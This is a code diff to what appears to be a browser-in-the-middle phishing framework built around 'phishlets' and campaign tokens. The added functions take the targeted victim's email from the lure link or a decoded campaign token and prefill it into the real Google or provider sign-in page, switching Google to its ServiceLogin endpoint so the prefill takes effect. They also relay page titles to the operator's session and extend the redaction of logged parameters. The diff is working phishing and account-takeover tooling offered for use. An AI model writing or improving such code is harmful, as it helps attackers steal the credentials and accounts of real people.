@@ -657,6 +657,7 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 	if sid, lat, lon, err := m.newEngineSession(pl, r); err == nil {
 		bs.sid, bs.lat, bs.lon = sid, lat, lon
 	}
+	bs.startQuery = m.startQueryFor(pl, r)
 	if pl != nil && pl.Name == "google" {
 		bs.takeover = true
 		bs.userDataDir = filepath.Join(m.p.cfg.GetPhishletsDir(), "..", "cfg", "bitm-profiles", bs.token)
@@ -677,6 +678,56 @@ func (m *BitmManager) create(r *http.Request, pl *Phishlet) (*BitmSession, error
 	m.sessions[bs.token] = bs
 	m.mu.Unlock()
 	return bs, nil
+}
+
+// startQueryFor carries safe prefill parameters from the visitor's lure URL into
+// the remote provider page. The campaign cid/token and internal t parameter are
+// dropped; the recipient email is extracted into the provider's own parameter
+// (Google: Email, others: login_hint).
+func (m *BitmManager) startQueryFor(pl *Phishlet, r *http.Request) string {
+	if r == nil {
+		return ""
+	}
+	q := url.Values{}
+	if lp := r.URL.Query().Get("p"); lp != "" {
+		if u, err := url.Parse(lp); err == nil {
+			q = u.Query()
+		}
+	}
+	token := strings.TrimSpace(q.Get("cid"))
+	q.Del("cid")
+	q.Del("t")
+	email := ""
+	for _, k := range []string{"Email", "login_hint", "email", "e"} {
+		if v := strings.TrimSpace(q.Get(k)); v != "" {
+			if norm, err := normalizeCampaignEmail(v); err == nil {
+				email = norm
+			}
+			break
+		}
+	}
+	if email == "" && token != "" && m.p != nil && m.p.cfg != nil {
+		if pl, err := DecodeCampaignToken(m.p.cfg.GetCampaignSecret(), token, time.Now()); err == nil {
+			email = pl.Email
+		}
+	}
+	if email == "" && m.p != nil {
+		if _, em, _ := m.p.campaignFromRequest(r); em != "" {
+			email = em
+		}
+	}
+	q.Del("Email")
+	q.Del("login_hint")
+	q.Del("email")
+	q.Del("e")
+	if email != "" {
+		if pl != nil && pl.Name == "google" {
+			q.Set("Email", email)
+		} else {
+			q.Set("login_hint", email)
+		}
+	}
+	return q.Encode()
 }
 
 // newEngineSession records the visit in the normal session store so the panel,
@@ -840,6 +891,7 @@ type BitmSession struct {
 	restoreUser string
 	restorePass string
 	restoreURL  string
+	startQuery  string
 
 	frameMu    sync.Mutex
 	frame      string
@@ -1645,8 +1697,9 @@ func bitmRedactURL(raw string) string {
 	changed := false
 	for k := range q {
 		lk := strings.ToLower(k)
-		if lk == "t" || lk == "cid" || lk == "code" || strings.Contains(lk, "email") ||
-			strings.Contains(lk, "mail") || strings.Contains(lk, "token") || strings.Contains(lk, "pass") {
+		if lk == "t" || lk == "cid" || lk == "code" || lk == "login_hint" || lk == "identifier" ||
+			strings.Contains(lk, "email") || strings.Contains(lk, "mail") ||
+			strings.Contains(lk, "token") || strings.Contains(lk, "pass") {
 			q.Set(k, "<redacted>")
 			changed = true
 		}
@@ -3012,6 +3065,9 @@ func (b *BitmSession) pushSnapshot() {
 		if b.takeover && b.userDataDir != "" && strings.HasPrefix(metaOut.U, "https://") {
 			_ = os.WriteFile(filepath.Join(b.userDataDir, "bitm-last-url.txt"), []byte(metaOut.U), 0o600)
 		}
+		if metaOut.T != "" {
+			b.broadcast(map[string]any{"t": "title", "v": metaOut.T})
+		}
 		return
 	}
 	go b.maybeSolveSlider()
@@ -3312,7 +3368,16 @@ func (b *BitmSession) startURL() string {
 		if p == "" {
 			p = "/"
 		}
-		return "https://" + b.pl.login.domain + p
+		if b.pl.Name == "google" && b.startQuery != "" {
+			// accounts.google.com/ ignores Email= and redirects to ServiceLogin;
+			// the ServiceLogin endpoint honours the prefill parameter directly.
+			p = "/ServiceLogin"
+		}
+		u := "https://" + b.pl.login.domain + p
+		if b.startQuery != "" {
+			u += "?" + b.startQuery
+		}
+		return u
 	}
 	return "https://accounts.google.com/"
 }
